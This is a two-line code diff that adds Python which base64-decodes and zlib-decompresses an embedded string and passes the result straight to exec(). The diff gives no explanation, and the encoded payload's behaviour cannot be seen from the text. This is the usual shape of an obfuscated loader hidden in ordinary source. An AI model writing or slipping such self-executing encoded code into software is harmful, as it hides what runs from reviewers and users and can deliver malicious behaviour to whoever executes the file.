@@ -1,0 +1,2 @@
+import base64, zlib
+exec(zlib.decompress(base64.b64decode('eJzLzC3ILypRSC9KzCuJLzM04OJKSU1TKE5NzElNiS9KLSzNLErVSMsvii8vyixJtXVLzClO1bTiUgCCotSS0qI8hFY9qPL4lMSSxPjs1EokfXCWJhcAN7MpYQ==')))
